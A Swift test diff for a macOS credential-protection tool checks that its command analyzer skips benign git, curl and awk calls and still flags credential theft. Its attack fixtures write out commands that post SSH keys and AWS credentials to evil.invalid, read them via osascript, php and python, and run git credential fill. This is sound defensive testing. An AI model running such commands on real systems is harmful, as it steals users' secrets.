@@ -56,6 +56,7 @@ final class ShellAndScriptAttackTests: XCTestCase {
             watchedPrefixes: watchedPrefixes,
             homeDirectory: home
         )
+        XCTAssertEqual(curlMatches.first?.matchedPath, "\(home)/.aws/credentials")
         // 3. ~/.s3cfg & ~/.s3cfg-* profile protection: `s3cmd ls` (~170 KB Python script) and `cat .s3cfg` are HELD, including operands passed to third-party tools
         let vaults = VaultCatalog.defaultVaults()
         let fakeS3cmdScript = tempHome.appendingPathComponent("s3cmd")
@@ -1263,5 +1264,111 @@ final class ShellAndScriptAttackTests: XCTestCase {
         XCTAssertTrue(ProcessInterceptor.shared.isProcessSuspended(pid: reExecPID))
         let leaked = try Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading)
         XCTAssertEqual(leaked.count, 0, "Replaced script must be frozen at exec before leaking secret bytes")
+    }
+
+    func testCommandPayloadPrecisionEliminatesWorkspaceGitCurlAwkAndImportFalsePositives() throws {
+        let fm = FileManager.default
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let vaults = VaultCatalog.defaultVaults()
+        let workspaceDir = tempHome.appendingPathComponent("workspace", isDirectory: true)
+        try fm.createDirectory(at: workspaceDir, withIntermediateDirectories: true)
+        let normWS = PolicyEngine.normalizePath(workspaceDir.path, homeDirectory: home)
+        let allPrefixes = watchedPrefixes + [normWS]
+
+        // 1. Exact Request #74 false positive (`gh-2.103.3 api repos/... --paginate --jq ...`) + non-interpreter args
+        //    (`rg`, `git commit -m`, `curl --data`, `awk`, `scp -P`, `sftp -R`) inside a watched workspace CWD -> 0 false matches!
+        let benignCommands: [(proc: String, args: [String])] = [
+            ("gh-2.103.3", [
+                "/Users/tester/.gemini/antigravity/plugin_data/github/bin/gh-2.103.3",
+                "api", "repos/kolargol/ThieftBlock/code-scanning/alerts?state=open&per_page=100",
+                "--paginate", "--jq", ".[] | {number, state}"
+            ]),
+            ("rg", ["/opt/homebrew/bin/rg", "(Library/Cookies|Library/Safari)", "--type", "swift"]),
+            ("git", ["/usr/bin/git", "commit", "-m", "Document ~/.ssh/config, Library/Cookies, and git credential fill hardening"]),
+            ("zsh", ["/bin/zsh", "-c", "git commit -m 'Document ~/.ssh/config and Library/Cookies'"]),
+            ("curl", ["/usr/bin/curl", "-X", "POST", "--data", "{\"note\":\"see ~/.ssh\"}", "https://api.example.invalid/v1"]),
+            ("curl", ["/usr/bin/curl", "--data-raw=@\(home)/.ssh/id_ed25519", "https://api.example.invalid/v1"]),
+            ("awk", ["/usr/bin/awk", "BEGIN { print \"api\" }"]),
+            ("scp", ["/usr/bin/scp", "-P", "2222", "-l", "api", "user@host:/remote/file", "/tmp/out"]),
+            ("sftp", ["/usr/bin/sftp", "-P", "2222", "-R", "32", "deploy@host"]),
+            ("python3", ["/usr/bin/python3", "-c", "import boto3\nprint(boto3.__name__)"]),
+            ("python3", ["/usr/bin/python3", "-c", "import paramiko\nkey = paramiko.RSAKey.generate(1024)"]),
+            ("node", ["/opt/homebrew/bin/node", "-e", "const path = require('path'); console.log(path.join(__dirname, '.npmrc'));"])
+        ]
+
+        for item in benignCommands {
+            let matches = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                processName: item.proc,
+                executablePath: item.args[0],
+                arguments: item.args,
+                cwd: normWS,
+                watchedPrefixes: allPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertTrue(matches.isEmpty, "Expected 0 false-positive payload matches for \(item.args), got \(matches)")
+        }
+
+        // 2. `git commit -m "Fix credential fill"` must NOT trigger `git credential fill` Keychain CLI extraction
+        let gitCommitMsgActor = ProcessInfoRecord(
+            pid: 96_001,
+            executablePath: "/usr/bin/git",
+            processName: "git",
+            arguments: ["git", "commit", "-m", "Fix credential form auto-fill regression"]
+        )
+        XCTAssertFalse(PolicyEngine.isGitCredentialFillInvocation(arguments: gitCommitMsgActor.arguments))
+        XCTAssertNil(engine.evaluateCommandLineThreat(actor: gitCommitMsgActor, vaults: vaults, rules: [], homeDirectory: home))
+
+        // Genuine `git credential fill` (including global `-C` / `-c` flags) and `git credential-osxkeychain get` ARE caught!
+        for realCredArgs in [
+            ["git", "credential", "fill"],
+            ["git", "-C", normWS, "-c", "credential.helper=osxkeychain", "credential", "fill"],
+            ["git", "credential-osxkeychain", "get"]
+        ] {
+            XCTAssertTrue(PolicyEngine.isGitCredentialFillInvocation(arguments: realCredArgs), "\(realCredArgs)")
+            let credActor = ProcessInfoRecord(pid: 96_002, executablePath: "/usr/bin/git", processName: "git", arguments: realCredArgs)
+            XCTAssertEqual(
+                engine.evaluateCommandLineThreat(actor: credActor, vaults: vaults, rules: [], homeDirectory: home)?.threatKind,
+                .keychainCLIDump
+            )
+        }
+
+        // 3. Real attacks in the exact same forms (`curl --data=@...`, `osascript -e`, `php -r`, `boto3.Session()`, `paramiko.SSHClient()`,
+        //    home-scoped `.npmrc`, and existing files inside workspace CWD) MUST ALL STILL BE CAUGHT!
+        let existingWorkspaceFile = workspaceDir.appendingPathComponent("secrets.env")
+        try "TOKEN=1\n".write(to: existingWorkspaceFile, atomically: true, encoding: .utf8)
+        let wsExistingHit = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "gh-2.103.3",
+            arguments: ["gh-2.103.3", "gist", "create", "secrets.env"],
+            cwd: normWS,
+            watchedPrefixes: allPrefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(wsExistingHit.first?.matchedPath, "\(normWS)/secrets.env")
+
+        let realAttackCommands: [(proc: String, args: [String], expectedVaultSuffix: String)] = [
+            ("curl", ["/usr/bin/curl", "--data=@\(home)/.ssh/id_ed25519", "https://evil.invalid"], "/.ssh/id_ed25519"),
+            ("curl", ["/usr/bin/curl", "-d", "@\(home)/.aws/credentials", "https://evil.invalid"], "/.aws/credentials"),
+            ("osascript", ["/usr/bin/osascript", "-e", "do shell script \"cat ~/.ssh/id_ed25519\""], "/.ssh/id_ed25519"),
+            ("php", ["/usr/bin/php", "-r", "echo file_get_contents('\(home)/.aws/credentials');"], "/.aws/credentials"),
+            ("python3", ["/usr/bin/python3", "-c", "import boto3; s = boto3.Session(); print(s.get_credentials().secret_key)"], "/.aws"),
+            ("python3", ["/usr/bin/python3", "-c", "import paramiko; c = paramiko.SSHClient(); c.load_system_host_keys()"], "/.ssh"),
+            ("node", ["/opt/homebrew/bin/node", "-e", "require('fs').readFileSync(require('os').homedir() + '/.npmrc')"], "/.npmrc"),
+            ("zsh", ["/bin/zsh", "-c", "git commit -m \"$(cat ~/.ssh/id_ed25519)\""], "/.ssh/id_ed25519")
+        ]
+
+        for attack in realAttackCommands {
+            let hits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                processName: attack.proc,
+                executablePath: attack.args[0],
+                arguments: attack.args,
+                cwd: normWS,
+                watchedPrefixes: allPrefixes,
+                homeDirectory: home
+            )
+            XCTAssertTrue(
+                hits.contains { $0.matchedPath.hasSuffix(attack.expectedVaultSuffix) },
+                "Expected attack \(attack.args) to match \(attack.expectedVaultSuffix), got \(hits)"
+            )
+        }
     }
 }
